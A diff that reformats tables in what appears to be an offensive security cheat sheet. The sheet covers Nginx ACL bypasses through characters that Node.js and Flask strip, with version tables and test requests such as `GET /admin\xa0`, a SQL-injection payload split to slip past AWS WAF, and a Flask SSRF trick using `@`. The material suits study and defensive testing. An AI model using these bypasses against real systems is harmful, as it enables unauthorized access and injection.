@@ -20,7 +20,7 @@ Nginx `location = /admin { deny all; }` uses exact matching. `/admin\xa0` → Ng
 Node.js strips `\x09` (tab), `\xa0` (non-breaking space), `\x0c` (form feed).
 
 | Nginx Version | Bypass Characters |
-| ---|---|
+| --- | --- |
 | 1.22.0 | `\xA0` |
 | 1.21.6 | `\xA0` |
 | 1.20.2 | `\xA0`, `\x09`, `\x0C` |
@@ -33,7 +33,7 @@ Test: `GET /admin\xa0 HTTP/1.1`
 werkzeug strips: `\x85`, `\xA0`, `\x1F`, `\x1E`, `\x1D`, `\x1C`, `\x0C`, `\x0B`, `\x09`
 
 | Nginx Version | Bypass Characters |
-|---|---|
+| --- | --- |
 | 1.22.0 | `\x85`, `\xA0` |
 | 1.21.6 | `\x85`, `\xA0` |
 | 1.20.2 – 1.16.1 | `\x85`, `\xA0`, `\x1F`, `\x1E`, `\x1D`, `\x1C`, `\x0C`, `\x0B` |
@@ -45,7 +45,7 @@ Test: `GET /admin\x85 HTTP/1.1` (`%C2%85`)
 Strips `\x09` (tab) and `\x3B` (semicolon).
 
 | Nginx Version | Bypass Characters |
-|---|---|
+| --- | --- |
 | 1.22.0 | `;` |
 | 1.21.6 | `;` |
 | 1.20.2 – 1.16.1 | `\x09`, `;` |
@@ -84,6 +84,7 @@ Node.js reassembles: `X-Query: Value\t' or '1'='1' --`; AWS WAF sees `X-Query: V
 ### Flask SSRF via `@`
 
 Flask accepts `@` before first `/`. If proxy code:
+
 ```python
 return get(f'{SITE_NAME}{path}').content
 # SITE_NAME = 'https://google.com' (no trailing slash)
